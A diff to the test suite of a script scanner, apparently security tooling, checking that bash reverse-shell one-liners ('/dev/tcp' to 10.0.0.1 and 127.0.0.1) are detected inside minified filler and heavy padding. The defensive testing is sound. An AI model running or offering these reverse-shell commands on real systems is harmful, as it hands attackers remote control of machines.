@@ -36,3 +36,11 @@ def test_command_buried_in_long_minified_line_is_still_found() -> None:
     data = filler + b"bash -i >& /dev/tcp/10.0.0.1/4444 0>&1;" + filler + b"\n"
     report = scan_bytes(data, "/home/u/x.js", engine=ENGINE)
     assert report.score >= 90, [h.rule_id for h in report.hits]
+
+
+def test_repeated_lines_neither_cost_time_nor_use_up_the_budget() -> None:
+    script = "x=1; ls /a/b/c\n" * 8000 + "bash -i >& /dev/tcp/127.0.0.1/9 0>&1\n"
+    started = time.monotonic()
+    report = scan_bytes(script.encode(), "padded.sh")
+    assert report.score >= 90
+    assert time.monotonic() - started < 1
